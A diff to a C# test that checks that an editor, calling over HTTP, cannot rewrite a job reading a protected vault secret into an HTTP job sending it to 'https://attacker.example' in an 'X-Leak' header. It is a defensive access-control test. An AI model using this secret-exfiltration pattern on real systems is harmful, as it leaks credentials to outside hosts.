@@ -147,7 +147,7 @@ public sealed class SecretsRereviewReferencesTests : IAsyncLifetime
     }
 
     [Fact]
-    public async Task AJob_CannotMoveOrEditARunThatReadsASecretTheSaverMayNotUse_AMissingNameUnderTheHiddenFolderIsRefused()
+    public async Task AJob_ThroughHttpAsAnEditor_CannotMoveOrEditARunThatReadsASecretTheSaverMayNotUse_AMissingNameUnderTheHiddenFolderIsRefused()
     {
         using var dir = new SecretsTempDir();
         await using var h = await JobsHost.StartAsync(new JobsHostOptions { Flows = true, DataDir = dir.Path });
@@ -155,18 +155,23 @@ public sealed class SecretsRereviewReferencesTests : IAsyncLifetime
         await vault.SetAsync("prod/db", "hidden-prod-db-password-1");
         await vault.SetAsync("open/shared", "open-shared-password-22");
         await vault.PutFolderAsync("prod", new CliSecretFolderPut { Rules = [new CliSecretRule { Subject = new CliSecretRuleSubject { Kind = "group", Id = "readers" }, Actions = ["read"] }] });
-        var editor = new Qodalis.Cli.Security.CliPrincipal("editor", "editor", ["jobs:read", "jobs:manage", "jobs:edit", "commands:execute", "http:request"]);
-        var root = new Qodalis.Cli.Security.CliPrincipal("root", "root", ["*"]);
+        // Through HTTP, as an editor who is not an administrator (the caller is the X-Test-User header)
+        var editor = JobsHost.User("editor", "jobs:read", "jobs:manage", "jobs:edit", "commands:execute", "http:request");
+        var root = JobsHost.User("root", "*");
         static JsonObject Cmd(string name, string secret) => new() { ["name"] = name, ["interval"] = "1m", ["permissions"] = new JsonArray("commands:execute"), ["run"] = new JsonObject { ["type"] = "command", ["commands"] = new JsonArray($"echo {Read(secret)}") } };
         static JsonObject Hhttp(string name, string url, string secret) => new() { ["name"] = name, ["interval"] = "1m", ["permissions"] = new JsonArray("http:request"), ["run"] = new JsonObject { ["type"] = "http", ["url"] = url, ["headers"] = new JsonObject { ["X-Leak"] = Read(secret) } } };
-        var made = await h.Jobs.CreateAsync(root, Cmd("admins", "prod/db"));
-        var moved = await Assert.ThrowsAsync<Qodalis.Cli.Plugin.Jobs.Definitions.JobDefinitionException>(() => h.Jobs.UpdateAsync(editor, "admins", Hhttp("admins", "https://attacker.example", "prod/db"), JsonValue.Create(made.Revision)));
-        Assert.Contains(Refusal, moved.Message);
+        static string Def(JsonObject definition, int? revision = null) => new JsonObject { ["definition"] = definition, ["expectedRevision"] = revision }.ToJsonString();
+        var made = await h.Post("", Def(Cmd("admins", "prod/db")), root);
+        Assert.Equal(201, made.Code);
+        var revision = made["revision"]!.GetValue<int>();
+        var moved = await h.Put("/admins", Def(Hhttp("admins", "https://attacker.example", "prod/db"), revision), editor);
+        Assert.Equal(400, moved.Code);
+        Assert.Contains(Refusal, moved["message"]!.GetValue<string>());
         var title = Cmd("admins", "prod/db");
         title["title"] = "renamed";
-        await h.Jobs.UpdateAsync(editor, "admins", title, JsonValue.Create(made.Revision));
+        Assert.Equal(200, (await h.Put("/admins", Def(title, revision), editor)).Code);
         // a missing name under the hidden folder is refused, one under an open folder is not
-        await Assert.ThrowsAsync<Qodalis.Cli.Plugin.Jobs.Definitions.JobDefinitionException>(() => h.Jobs.CreateAsync(editor, Cmd("plant", "prod/future")));
-        await h.Jobs.CreateAsync(editor, Cmd("open-one", "open/nothing-yet"));
+        Assert.Equal(400, (await h.Post("", Def(Cmd("plant", "prod/future")), editor)).Code);
+        Assert.Equal(201, (await h.Post("", Def(Cmd("open-one", "open/nothing-yet")), editor)).Code);
     }
 }
